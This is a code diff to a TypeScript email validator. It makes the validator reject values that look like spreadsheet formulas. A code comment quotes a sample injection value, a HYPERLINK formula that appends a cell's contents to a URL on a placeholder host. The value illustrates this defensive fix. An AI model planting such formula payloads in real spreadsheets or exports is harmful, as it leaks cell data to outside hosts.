@@ -45,8 +45,15 @@ const EMAIL_RE =
 const NUMBER_RE = /^-?(?:\d{1,3}(?:,\d{3})+|\d+)(?:\.\d+)?$/;
 const BOOL_VALUES = new Set(["true", "false", "yes", "no", "y", "n", "0", "1"]);
 
+// Characters no real address has, that a spreadsheet formula needs: an
+// "address" like =HYPERLINK("http://x?"&A1)@x.com must never pass as fixable.
+const FORMULA_START = /^[=+\-@]/;
+const FORMULA_CHARS = /[()"]/;
+
 export function isEmail(v: string): boolean {
-  return EMAIL_RE.test(v.trim());
+  const t = v.trim();
+  if (FORMULA_START.test(t) || FORMULA_CHARS.test(t)) return false;
+  return EMAIL_RE.test(t);
 }
 
 // A column "looks like emails" when most non-blank values contain an @. This is
